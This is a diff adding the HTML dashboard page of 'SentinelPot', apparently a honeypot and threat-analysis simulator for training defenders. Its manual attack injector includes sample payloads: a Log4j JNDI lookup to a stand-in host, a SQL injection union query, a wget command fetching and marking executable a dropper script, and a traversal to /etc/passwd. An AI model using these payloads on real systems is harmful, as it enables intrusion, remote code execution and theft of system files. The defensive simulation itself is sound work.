@@ -1,0 +1,257 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SentinelPot — Advanced Honeypot & Threat Analysis Simulator</title>
+    <link rel="stylesheet" href="/styles.css">
+    <script src="https://cdn.jsdelivr.net/npm/chart.js@4.4.3/dist/chart.umd.min.js"></script>
+</head>
+<body>
+    <header class="topbar">
+        <div class="brand">
+            <div class="logo-dot"></div>
+            <div>
+                <h1>SentinelPot <span class="ver-tag">v2.0 SOC</span></h1>
+                <span class="subtitle">Honeypot Attack, Active Defense &amp; Threat Analysis Simulator</span>
+            </div>
+        </div>
+
+        <div class="sim-controls">
+            <span id="simStatusBadge" class="badge badge-live">LIVE</span>
+            <button id="btnToggleSim" class="btn btn-primary">Pause</button>
+            <button id="btnResetSim" class="btn btn-danger">Reset</button>
+
+            <label class="control-group toggle-wrap" title="Auto-quarantine IPs with Risk Score >= 90">
+                <input id="autoDefenseToggle" type="checkbox">
+                <span>Auto-Defense</span>
+            </label>
+
+            <label class="control-group">
+                <span>Scenario</span>
+                <select id="presetSelect">
+                    <option value="MIXED_NOISE">Mixed Background Noise</option>
+                    <option value="CREDENTIAL_STUFFING">Credential Stuffing Wave</option>
+                    <option value="WEB_EXPLOITATION">Web Exploitation Surge</option>
+                    <option value="APT_RECON">APT Recon &amp; Lateral Movement</option>
+                </select>
+            </label>
+
+            <label class="control-group">
+                <span>Intensity: <strong id="intensityVal">1</strong>x</span>
+                <input id="intensityRange" type="range" min="1" max="5" value="1">
+            </label>
+
+            <div class="export-group">
+                <a href="/api/reports/markdown" class="btn btn-secondary">Case Study (.md)</a>
+                <a href="/api/reports/csv" class="btn btn-secondary">CSV</a>
+            </div>
+        </div>
+    </header>
+
+    <main class="container">
+        <!-- KPI Strip -->
+        <section class="kpi-grid">
+            <div class="kpi-card">
+                <div class="kpi-label">Total Captured Events</div>
+                <div class="kpi-value" id="kpiTotal">0</div>
+            </div>
+            <div class="kpi-card kpi-critical">
+                <div class="kpi-label">Critical Alerts</div>
+                <div class="kpi-value" id="kpiCritical">0</div>
+            </div>
+            <div class="kpi-card kpi-high">
+                <div class="kpi-label">High Alerts</div>
+                <div class="kpi-value" id="kpiHigh">0</div>
+            </div>
+            <div class="kpi-card">
+                <div class="kpi-label">Unique Threat Actors</div>
+                <div class="kpi-value" id="kpiActors">0</div>
+            </div>
+            <div class="kpi-card">
+                <div class="kpi-label">Avg Risk Score</div>
+                <div class="kpi-value" id="kpiAvgRisk">0.0</div>
+            </div>
+            <div class="kpi-card kpi-blocked">
+                <div class="kpi-label">Quarantined IPs</div>
+                <div class="kpi-value" id="kpiBlocked">0</div>
+            </div>
+        </section>
+
+        <!-- Active Security Alerts -->
+        <section id="alertsPanel" class="panel alerts-panel hidden">
+            <div class="panel-header">
+                <h2>Active Critical Security Alerts (<span id="alertCount">0</span>)</h2>
+                <button id="btnAckAll" class="btn btn-secondary">Acknowledge All</button>
+            </div>
+            <div id="alertsList" class="alerts-list"></div>
+        </section>
+
+        <!-- Honeypot Sensors + Manual Injector -->
+        <section class="two-col">
+            <div class="panel">
+                <div class="panel-header">
+                    <h2>Virtual Honeypot Sensors (Decoys)</h2>
+                    <span class="hint">Click to enable/disable decoy</span>
+                </div>
+                <div id="nodesGrid" class="nodes-grid"></div>
+            </div>
+
+            <div class="panel">
+                <div class="panel-header">
+                    <h2>Manual Attack Injector</h2>
+                    <span class="hint">Test threat analyzer, alerts &amp; active defense</span>
+                </div>
+                <form id="injectForm" class="inject-form">
+                    <div class="form-row">
+                        <input id="injIp" type="text" placeholder="Source IP (e.g. 203.0.113.99)" value="203.0.113.99">
+                        <select id="injNode">
+                            <option value="WEB-01">WEB-01 (HTTP :8080)</option>
+                            <option value="SSH-01">SSH-01 (SSH :2222)</option>
+                            <option value="SMB-01">SMB-01 (SMB :445)</option>
+                            <option value="DB-01">DB-01 (MySQL :3306)</option>
+                        </select>
+                    </div>
+                    <input id="injPayload" type="text" placeholder="Attack payload..." value="POST /login?user=admin' OR 1=1 --">
+                    <div class="quick-fills">
+                        <button type="button" class="chip" data-node="WEB-01" data-payload="GET / HTTP/1.1 | User-Agent: ${jndi:ldap://evil.sim:1389/a}">Log4j JNDI</button>
+                        <button type="button" class="chip" data-node="WEB-01" data-payload="GET /api/users?id=1 UNION SELECT username,password FROM users--">SQLi Union</button>
+                        <button type="button" class="chip" data-node="SSH-01" data-payload="wget http://198.51.100.22/dropper.sh && chmod +x dropper.sh">SSH Dropper</button>
+                        <button type="button" class="chip" data-node="WEB-01" data-payload="GET /download?file=../../../../etc/passwd">LFI Traversal</button>
+                        <button type="submit" class="btn btn-primary">Inject Attack</button>
+                    </div>
+                </form>
+            </div>
+        </section>
+
+        <!-- Charts -->
+        <section class="three-col">
+            <div class="panel">
+                <div class="panel-header">
+                    <h2>Real-Time Risk Timeline</h2>
+                </div>
+                <div class="chart-wrap">
+                    <canvas id="timelineChart"></canvas>
+                </div>
+            </div>
+            <div class="panel">
+                <div class="panel-header">
+                    <h2>MITRE ATT&amp;CK Breakdown</h2>
+                </div>
+                <div class="chart-wrap">
+                    <canvas id="mitreChart"></canvas>
+                </div>
+            </div>
+            <div class="panel">
+                <div class="panel-header">
+                    <h2>Origin Countries &amp; Services</h2>
+                </div>
+                <div id="geoList" class="geo-list"></div>
+                <div class="chart-wrap-sm">
+                    <canvas id="serviceChart"></canvas>
+                </div>
+            </div>
+        </section>
+
+        <!-- Live Attack Feed with Filters -->
+        <section class="panel">
+            <div class="panel-header wrap-header">
+                <div>
+                    <h2>Live Attack Telemetry Feed</h2>
+                    <span class="hint">Real-time SSE stream &bull; Click a row to inspect IOCs &amp; decoy response</span>
+                </div>
+                <div class="filter-bar">
+                    <input id="filterSearch" type="text" placeholder="Filter IP, payload, MITRE...">
+                    <select id="filterSeverity">
+                        <option value="ALL">All Severities</option>
+                        <option value="CRITICAL">CRITICAL</option>
+                        <option value="HIGH">HIGH</option>
+                        <option value="MEDIUM">MEDIUM</option>
+                        <option value="LOW">LOW</option>
+                    </select>
+                    <select id="filterNode">
+                        <option value="ALL">All Nodes</option>
+                        <option value="SSH-01">SSH-01</option>
+                        <option value="WEB-01">WEB-01</option>
+                        <option value="SMB-01">SMB-01</option>
+                        <option value="DB-01">DB-01</option>
+                    </select>
+                </div>
+            </div>
+            <div class="table-wrap">
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Time</th>
+                            <th>Source IP</th>
+                            <th>Node</th>
+                            <th>Category</th>
+                            <th>MITRE</th>
+                            <th>Risk</th>
+                            <th>Severity</th>
+                            <th>Payload</th>
+                        </tr>
+                    </thead>
+                    <tbody id="eventsBody"></tbody>
+                </table>
+            </div>
+        </section>
+
+        <!-- Top Threat Actors -->
+        <section class="panel">
+            <div class="panel-header">
+                <h2>Correlated Threat Actor Sessions</h2>
+                <span class="hint">Click a row to open Kill-Chain Dossier &bull; Use Action to Block/Unblock</span>
+            </div>
+            <div class="table-wrap">
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Source IP</th>
+                            <th>Country / ASN</th>
+                            <th>Adversary Profile</th>
+                            <th>Events</th>
+                            <th>Max Risk</th>
+                            <th>Avg Risk</th>
+                            <th>Severity</th>
+                            <th>Observed MITRE IDs</th>
+                            <th>Defense</th>
+                        </tr>
+                    </thead>
+                    <tbody id="sessionsBody"></tbody>
+                </table>
+            </div>
+        </section>
+    </main>
+
+    <!-- Event Inspector Modal -->
+    <div id="eventModal" class="modal hidden">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3>Attack Event Telemetry Inspector</h3>
+                <div class="modal-actions">
+                    <button id="modalBlockBtn" class="btn btn-danger">Quarantine IP</button>
+                    <button id="closeModal" class="btn btn-secondary">Close</button>
+                </div>
+            </div>
+            <pre id="modalBody" class="modal-pre"></pre>
+        </div>
+    </div>
+
+    <!-- Threat Actor Dossier Modal -->
+    <div id="dossierModal" class="modal hidden">
+        <div class="modal-content modal-wide">
+            <div class="modal-header">
+                <h3 id="dossierTitle">Threat Actor Kill-Chain Dossier</h3>
+                <div class="modal-actions">
+                    <button id="dossierBlockBtn" class="btn btn-danger">Quarantine IP</button>
+                    <button id="closeDossier" class="btn btn-secondary">Close</button>
+                </div>
+            </div>
+            <div id="dossierTimeline" class="dossier-timeline"></div>
+        </div>
+    </div>
+
+    <script src="/app.js"></script>
+</body>
+</html>
